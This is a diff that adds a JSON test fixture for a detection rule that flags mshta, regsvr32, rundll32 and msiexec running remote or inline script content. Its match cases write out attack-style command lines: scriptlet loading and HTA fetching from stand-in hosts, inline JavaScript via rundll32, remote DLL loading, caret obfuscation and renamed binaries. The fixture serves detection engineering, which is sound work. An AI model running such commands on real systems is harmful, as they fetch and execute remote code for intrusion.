@@ -1,0 +1,204 @@
+{
+  "rule": "rule.signed_tool_runs_remote_content",
+  "description": "mshta, regsvr32, rundll32 or msiexec given an address to run, or script text, matches, in both path forms and with the tricks of the folding, and so do two of them under another name; an agent's package with its server's address, a web page opened through url.dll and Windows' WebDAV client do not.",
+  "cases": [
+    {
+      "name": "regsvr32 runs a scriptlet from an address -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\regsvr32.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "regsvr32 /s /n /u /i:https://files.example/a.sct scrobj.dll"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "device form: mshta opens a page -> match",
+      "event": {
+        "Image": "\\Device\\HarddiskVolume3\\Windows\\System32\\mshta.exe",
+        "ParentImage": "\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe",
+        "CommandLine": "mshta http://203.0.113.20/a.hta"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "tricks: blanks, carets, quotes and slashes -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\msiexec.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "msiexec.exe   /q^n   \"/i\"   \"ht^tps://files.example/pack.msi\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "mshta runs VBScript text -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "mshta.exe vbscript:Close(MsgBox(\"hello\"))"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "rundll32 runs JavaScript text -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";alert('hello')"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "rundll32 loads a DLL from another computer -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\rundll32.exe\" \\\\203.0.113.20\\share\\lib.dll,Run"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "rundll32 installs a ClickOnce program from an address -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "ParentImage": "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\rundll32.exe\" \"C:\\Windows\\System32\\dfshim.dll\",ShOpenVerbApplication https://apps.example.com/orders/Orders.application"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "msiexec with the address joined to the switch -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\msiexec.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "msiexec /quiet /ihttps://files.example/pack.msi"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "regsvr32 runs a scriptlet from a share -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\regsvr32.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "regsvr32 /s /n /u /i:\\\\203.0.113.20\\share\\a.sct scrobj.dll"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "regsvr32 under another name -> match",
+      "event": {
+        "Image": "C:\\ProgramData\\Tools\\rs.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "rs.exe /s /i:http://203.0.113.20/a.sct scrobj.dll"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "rundll32 under another name -> match",
+      "event": {
+        "Image": "C:\\ProgramData\\Tools\\rd.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "rd.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";alert('hello')"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a package's password is hidden -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\msiexec.exe",
+        "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+        "CommandLine": "msiexec.exe /i https://files.example/agent.msi /qn PASSWORD=<redacted> SITE=madrid"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "regsvr32 with the address's password hidden -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\regsvr32.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "regsvr32 /s /n /u /i:https://bob:<redacted>@files.example/a.sct scrobj.dll"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "expected false alarm: a package from its vendor's address -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\msiexec.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "msiexec.exe /i https://downloads.example.com/monitor/monitor-6.3-x64.msi /qn SERVER=mon01.corp.example.com"
+      },
+      "expected_match": true
+    },
+    {
+      "name": "near miss: regsvr32 with a scriptlet of this computer -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\regsvr32.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "regsvr32 /s /n /u /i:C:\\Tools\\a.sct scrobj.dll"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "the line is not known (CommandLine null) -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\regsvr32.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": null
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: regsvr32 registers a library -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\regsvr32.exe",
+        "ParentImage": "C:\\Windows\\System32\\msiexec.exe",
+        "CommandLine": "\"C:\\Windows\\System32\\regsvr32.exe\" /s \"C:\\Program Files\\Example\\shellext.dll\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: an agent's package with its server's address -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\msiexec.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "msiexec.exe /i \"C:\\Deploy\\agent.msi\" /qn SERVERURL=https://rmm.example.com/ SITE=madrid"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a program opens a page in the browser -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "ParentImage": "C:\\Program Files\\Example\\Invoicing\\Invoicing.exe",
+        "CommandLine": "rundll32.exe url.dll,FileProtocolHandler https://help.example.com/invoicing/"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: Windows' WebDAV client -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+        "CommandLine": "rundll32.exe C:\\Windows\\system32\\davclnt.dll,DavSetCookie intranet.example.com https://intranet.example.com/sites/finance/"
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: an HTML application of this computer -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "ParentImage": "C:\\Program Files (x86)\\Example\\Ledger\\Ledger.exe",
+        "CommandLine": "\"C:\\Windows\\SysWOW64\\mshta.exe\" \"C:\\Program Files (x86)\\Example\\Ledger\\Help\\about.hta\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a shared printer -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\rundll32.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "rundll32 printui.dll,PrintUIEntry /in /n\\\\PRINTSRV01\\HP-2F"
+      },
+      "expected_match": false
+    }
+  ]
+}
